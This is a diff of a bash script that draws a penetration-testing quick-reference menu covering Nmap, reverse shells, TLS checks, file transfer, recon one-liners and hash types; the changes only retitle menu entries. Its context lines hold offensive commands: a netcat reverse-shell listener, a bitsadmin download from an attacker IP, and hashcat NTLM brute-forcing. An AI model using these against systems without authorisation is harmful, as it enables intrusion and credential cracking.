@@ -5,15 +5,15 @@ quick_ref_menu() {
     while true; do
         local c
         c=$(dialog --backtitle "$(backtitle)" \
-            --title "  📋 Quick Reference Cheatsheet  " \
-            --menu "\n  Fast access to essential commands:\n" 20 65 7 \
-            "1" "  🗺️   NMAP — Top scan commands" \
-            "2" "  🌀  Reverse Shells — All platforms" \
-            "3" "  🔒  SSL / Certs — Quick checks" \
-            "4" "  📦  File Transfer — Methods" \
-            "5" "  🎯  One-Liners — Recon" \
-            "6" "  🌐  Ports — Top 50 quick view" \
-            "7" "  🔑  Passwords — Hash types" \
+            --title " Quick reference " \
+            --menu "\n  Choose one:\n" 20 65 7 \
+            "1" "Nmap: the main scans" \
+            "2" "Reverse shells: all platforms" \
+            "3" "TLS: quick checks" \
+            "4" "File transfer: methods" \
+            "5" "One-liners: recon" \
+            "6" "Common ports" \
+            "7" "Password hash types" \
             3>&1 1>&2 2>&3) || return 0
         case "$c" in
             1) _qr_nmap ;;
@@ -27,7 +27,7 @@ quick_ref_menu() {
     done
 }
 
-_qr_nmap() { show_page "NMAP — Top Scan Commands" \
+_qr_nmap() { show_page "Nmap: the main scans" \
 "  # Ping sweep
   nmap -sn -PE <RANGE>
 
@@ -58,7 +58,7 @@ _qr_nmap() { show_page "NMAP — Top Scan Commands" \
   # From file
   nmap -iL targets.txt"; }
 
-_qr_revshells() { show_page "Reverse Shells — All Platforms" \
+_qr_revshells() { show_page "Reverse shells: all platforms" \
 "  # LISTENER (always run first)
   nc -lvnp 4444
 
@@ -110,7 +110,7 @@ _qr_revshells() { show_page "Reverse Shells — All Platforms" \
   stty raw -echo; fg
   export TERM=xterm"; }
 
-_qr_ssl() { show_page "SSL / Certs — Quick Checks" \
+_qr_ssl() { show_page "TLS: quick checks" \
 "  # Get server cert
   openssl s_client -connect <HOST>:443 </dev/null \\
     2>/dev/null | openssl x509 -noout -text
@@ -143,7 +143,7 @@ _qr_ssl() { show_page "SSL / Certs — Quick Checks" \
   # Decode PEM to text
   openssl x509 -in cert.pem -text -noout"; }
 
-_qr_filetransfer() { show_page "File Transfer — Methods" \
+_qr_filetransfer() { show_page "File transfer: methods" \
 "  # PYTHON HTTP Server (serve files)
   python3 -m http.server 8080
 
@@ -164,7 +164,7 @@ _qr_filetransfer() { show_page "File Transfer — Methods" \
   nc -lvnp 9999 > <FILE>
 
   # BASE64 transfer (in-band)
-  base64 -w0 <FILE>     # encode → copy string
+  base64 -w0 <FILE>     # encode, then copy the string
   echo '<B64>' | base64 -d > <FILE>
 
   # SMB share (Impacket)
@@ -185,7 +185,7 @@ _qr_filetransfer() { show_page "File Transfer — Methods" \
   # Bitsadmin (Windows)
   bitsadmin /transfer job http://<IP>/<FILE> C:\\<FILE>"; }
 
-_qr_oneliners() { show_page "One-Liners — Recon & Enumeration" \
+_qr_oneliners() { show_page "One-liners: recon" \
 "  # Ping sweep (bash)
   for i in {1..254}; do ping -c1 -W1 192.168.1.\$i &>/dev/null && echo \"UP: 192.168.1.\$i\"; done
 
@@ -227,9 +227,9 @@ _qr_oneliners() { show_page "One-Liners — Recon & Enumeration" \
     crontab -u \$u -l 2>/dev/null | grep -v '^#'
   done"; }
 
-_qr_hashes() { show_page "Password Hash Types Reference" \
+_qr_hashes() { show_page "Password hash types" \
 "  HASH IDENTIFICATION
-  ────────────────────
+  ─────────────────────
   \$1\$...        MD5 crypt (Linux)
   \$2a\$/\$2y\$...  bcrypt
   \$5\$...        SHA-256 crypt (Linux)
@@ -277,7 +277,7 @@ _qr_hashes() { show_page "Password Hash Types Reference" \
   hashcat -a 3 -m 1000 hashes.txt ?a?a?a?a?a?a?a?a
 
   HASHCAT MODES REFERENCE
-  ────────────────────────
+  ───────────────────────
   0     MD5
   100   SHA1
   1000  NTLM
